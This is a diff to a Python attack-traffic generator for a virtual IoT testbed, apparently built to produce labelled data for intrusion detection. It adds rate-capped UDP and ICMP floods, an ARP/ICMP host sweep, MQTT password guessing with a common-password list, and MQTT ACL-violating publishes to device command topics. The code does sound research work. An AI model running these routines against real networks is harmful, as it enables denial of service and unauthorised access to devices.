@@ -1,10 +1,20 @@
 """Bounded attack generator for the virtual testbed.
 
-One container, two families selected by ATTACK_FAMILY:
+One container, several families selected by ATTACK_FAMILY (the same file also runs inside a
+benign device's container for the attacker-identity control, ADR-009):
 
   flood_tcp  : a rate-limited TCP SYN flood against a target (the broker, reached through
                the gateway). Half-open SYNs with varied source ports and sequence numbers.
   scan_port  : a TCP connect() scan of a port range on one device, sequential, one try each.
+  flood_udp  : rate-limited UDP datagrams (random source port, 64-byte payload) to TARGET_PORT.
+  flood_icmp : rate-limited ICMP echo requests to TARGET_IP.
+  scan_host  : ICMP echo + implicit ARP sweep of SWEEP_CIDRS (default 10.10.1.0/24 and the broker).
+  mqtt_auth_abuse  : repeated MQTT CONNECTs with wrong credentials to the authenticated listener.
+  mqtt_topic_abuse : MQTT subscribe/publish to topics the client id is not allowed to use (broker ACL).
+
+ATTACK_BENIGN_PHASE=1 makes the container also publish benign MQTT under its own identity for
+BENIGN_AFTER_S seconds after the attack and during the START_OFFSET_S wait before it, so the
+attacker address is not a label proxy. Phase markers are `benign_phase_start/stop`, never *_begin.
 
 Both are deliberately small so the laptop is never harmed:
   - the flood rate is RATE_PPS, hard-capped at MAX_PPS (default ceiling 200);
@@ -22,6 +32,7 @@ import os
 import random
 import socket
 import time
+from ipaddress import ip_address, ip_network
 
 ATTACK_FAMILY = os.environ.get("ATTACK_FAMILY", "flood_tcp")
 DEVICE_ID = os.environ.get("DEVICE_ID", "attacker-01")
@@ -34,6 +45,15 @@ MAX_PPS = float(os.environ.get("MAX_PPS", "200"))          # hard ceiling so the
 SCAN_PORT_LO = int(os.environ.get("SCAN_PORT_LO", "1"))
 SCAN_PORT_HI = int(os.environ.get("SCAN_PORT_HI", "1024"))
 SEED = int(os.environ.get("SEED", "1"))
+BROKER_HOST = os.environ.get("BROKER_HOST", "10.10.2.10")
+AUTH_PORT = int(os.environ.get("AUTH_PORT", "1884"))          # authenticated mosquitto listener
+SWEEP_CIDRS = os.environ.get("SWEEP_CIDRS", "10.10.1.0/24,10.10.2.10/32")
+SWEEP_ROUNDS = int(os.environ.get("SWEEP_ROUNDS", "2"))
+BENIGN_PHASE = os.environ.get("ATTACK_BENIGN_PHASE", "0") == "1"
+BENIGN_AFTER_S = float(os.environ.get("BENIGN_AFTER_S", "20"))
+BENIGN_PERIOD_S = float(os.environ.get("BENIGN_PERIOD_S", "2.0"))
+# Testbed-only credentials (broker password file is built from the first pair in brokers/Dockerfile).
+GOOD_USER, GOOD_PASS = "operator", "iot-demo-pass"
 
 rng = random.Random(SEED)
 
@@ -85,15 +105,167 @@ def port_scan():
     log("scan_end", tried=tried, open_ports=open_ports)
 
 
+def paced(pps):
+    """Seconds between operations; pps is always clamped to MAX_PPS (host safety)."""
+    return 1.0 / min(pps, MAX_PPS)
+
+
+def flood(kind):
+    """Shared bounded loop for the packet floods: build one packet, send, sleep, until the deadline."""
+    from scapy.all import ICMP, IP, UDP, Raw, send
+
+    interval = paced(RATE_PPS)
+    deadline = time.time() + DURATION_S
+    sent = 0
+    log("flood_begin", kind=kind, target=TARGET_IP, port=TARGET_PORT, rate_pps=min(RATE_PPS, MAX_PPS), duration_s=DURATION_S)
+    while time.time() < deadline:
+        if kind == "udp":
+            pkt = IP(dst=TARGET_IP) / UDP(sport=rng.randint(1024, 65535), dport=TARGET_PORT) / Raw(rng.randbytes(64))
+        else:
+            pkt = IP(dst=TARGET_IP) / ICMP(id=rng.randint(0, 65535), seq=sent & 0xFFFF) / Raw(rng.randbytes(56))
+        send(pkt, verbose=0)
+        sent += 1
+        if sent % 100 == 0:
+            log("flood_progress", sent=sent)
+        time.sleep(interval)
+    log("flood_end", sent=sent)
+
+
+def host_sweep():
+    """Sweep SWEEP_CIDRS: broadcast ARP who-has for on-link addresses (L2, never blocks on an absent
+    host; scapy L3 sends to absent on-link hosts wait on kernel ARP, ~1 host/s, see E-WS1-04-fail),
+    ICMP echo for routed addresses (the broker, through the gateway)."""
+    from scapy.all import ARP, ICMP, IP, Ether, send, sendp
+
+    own = os.environ.get("OWN_IP", "10.10.1.66")
+    lan = ip_network(os.environ.get("OWN_NET", "10.10.1.0/24"))
+    targets = [str(h) for c in SWEEP_CIDRS.split(",") for h in (ip_network(c, strict=False).hosts()) if str(h) != own]
+    interval = paced(RATE_PPS)
+    deadline = time.time() + DURATION_S
+    arp = icmp = 0
+    log("sweep_begin", cidrs=SWEEP_CIDRS, hosts=len(targets), rounds=SWEEP_ROUNDS, rate_pps=min(RATE_PPS, MAX_PPS))
+    for rnd in range(SWEEP_ROUNDS):
+        for t in targets:
+            if time.time() >= deadline:
+                log("sweep_truncated", reason="duration_reached", round=rnd)
+                log("sweep_end", arp_probes=arp, icmp_probes=icmp)
+                return
+            if ip_address(t) in lan:
+                sendp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(op=1, psrc=own, pdst=t), verbose=0)
+                arp += 1
+            else:
+                send(IP(dst=t) / ICMP(id=rnd, seq=icmp & 0xFFFF), verbose=0)
+                icmp += 1
+            time.sleep(interval)
+    log("sweep_end", arp_probes=arp, icmp_probes=icmp)
+
+
+def _lenstr(b):
+    return len(b).to_bytes(2, "big") + b
+
+
+def mqtt_auth_abuse():
+    """Hand-built MQTT 3.1.1 CONNECT with a wrong password, one TCP connection per attempt."""
+    users = ["admin", "root", "mqtt", GOOD_USER]          # a real username with wrong passwords too
+    words = ["admin", "password", "123456", "mqtt", "letmein", "iot", "secret"]  # never GOOD_PASS
+    interval = paced(RATE_PPS)
+    deadline = time.time() + DURATION_S
+    tried = refused = 0
+    log("auth_abuse_begin", target=TARGET_IP, port=AUTH_PORT, attempts_per_s=min(RATE_PPS, MAX_PPS))
+    while time.time() < deadline:
+        u, p = rng.choice(users), rng.choice(words)
+        body = b"\x00\x04MQTT\x04\xc2\x00\x1e" + _lenstr(f"abuse-{tried}".encode()) + _lenstr(u.encode()) + _lenstr(p.encode())
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(1.0)
+        try:
+            s.connect((TARGET_IP, AUTH_PORT))
+            s.sendall(b"\x10" + bytes([len(body)]) + body)
+            ack = s.recv(4)
+            if len(ack) == 4 and ack[3] != 0:
+                refused += 1
+        except OSError:
+            pass
+        finally:
+            s.close()
+        tried += 1
+        if tried % 25 == 0:
+            log("auth_abuse_progress", tried=tried, refused=refused)
+        time.sleep(interval)
+    log("auth_abuse_end", tried=tried, refused=refused)
+
+
+def mqtt_topic_abuse():
+    """Each round: a fresh anonymous connection that subscribes to and publishes on topics the
+    broker ACL (home/<client id>/#) does not allow, including another device's command topic."""
+    import paho.mqtt.client as mqtt
+
+    forbidden = ["admin/config", "factory/plc-01/setpoint", "home/smart-plug-01/cmd", "home/temp-sensor-01/cmd"]
+    interval = paced(RATE_PPS)
+    deadline = time.time() + DURATION_S
+    rounds = denied_ops = 0
+    log("topic_abuse_begin", target=TARGET_IP, port=TARGET_PORT, rounds_per_s=min(RATE_PPS, MAX_PPS))
+    while time.time() < deadline:
+        c = mqtt.Client(mqtt.CallbackAPIVersion.VERSION2, client_id=DEVICE_ID, clean_session=True)
+        try:
+            c.connect(TARGET_IP, TARGET_PORT, keepalive=10)
+            c.loop_start()
+            c.subscribe("$SYS/#"); c.subscribe("admin/#")
+            for t in rng.sample(forbidden, 2):
+                c.publish(t, json.dumps({"on": True, "req_id": rounds}), qos=0)
+                denied_ops += 1
+            denied_ops += 2
+            time.sleep(0.3)
+        except OSError as e:
+            log("topic_abuse_error", error=str(e))
+        finally:
+            c.loop_stop(); c.disconnect()
+        rounds += 1
+        time.sleep(interval)
+    log("topic_abuse_end", rounds=rounds, denied_ops_attempted=denied_ops)
+
+
+def benign_phase(seconds, tag):
+    """Benign MQTT under this container's own identity: short connect-publish-disconnect
+    sessions to the anonymous listener (allowed topics only) and, once, a valid authenticated
+    session on the auth listener, so attacker address, client id and port 1884 all occur in benign flows."""
+    import paho.mqtt.publish as publish
+
+    log("benign_phase_start", phase=tag, seconds=seconds)
+    deadline = time.time() + seconds
+    n = 0
+    authed = False
+    while time.time() < deadline:
+        try:
+            if not authed:
+                publish.single(f"ops/{DEVICE_ID}/hello", json.dumps({"n": n}), hostname=BROKER_HOST, port=AUTH_PORT,
+                               client_id=DEVICE_ID, auth={"username": GOOD_USER, "password": GOOD_PASS})
+                authed = True
+                log("benign_auth_publish", phase=tag)
+            publish.single(f"home/{DEVICE_ID}/state", json.dumps({"seq": n, "ts": time.time()}),
+                           hostname=BROKER_HOST, port=1883, client_id=DEVICE_ID)
+            log("benign_publish", phase=tag, seq=n)
+        except OSError as e:
+            log("benign_error", error=str(e))
+        n += 1
+        time.sleep(max(0.2, rng.gauss(BENIGN_PERIOD_S, BENIGN_PERIOD_S * 0.3)))
+    log("benign_phase_stop", phase=tag, publishes=n)
+
+
 def main():
     log("start", family=ATTACK_FAMILY, start_offset_s=START_OFFSET_S, seed=SEED)
-    time.sleep(START_OFFSET_S)  # the scenario's label_window start_offset_s matches this
-    if ATTACK_FAMILY == "flood_tcp":
-        syn_flood()
-    elif ATTACK_FAMILY == "scan_port":
-        port_scan()
+    if BENIGN_PHASE:
+        benign_phase(START_OFFSET_S, "before")
     else:
+        time.sleep(START_OFFSET_S)  # the scenario's label_window start_offset_s matches this
+    fn = {"flood_tcp": syn_flood, "scan_port": port_scan, "flood_udp": lambda: flood("udp"),
+          "flood_icmp": lambda: flood("icmp"), "scan_host": host_sweep, "mqtt_auth_abuse": mqtt_auth_abuse,
+          "mqtt_topic_abuse": mqtt_topic_abuse}.get(ATTACK_FAMILY)
+    if fn is None:
         log("error", reason="unknown ATTACK_FAMILY", family=ATTACK_FAMILY)
+    else:
+        fn()
+    if BENIGN_PHASE:
+        benign_phase(BENIGN_AFTER_S, "after")
     log("stop")
 
 
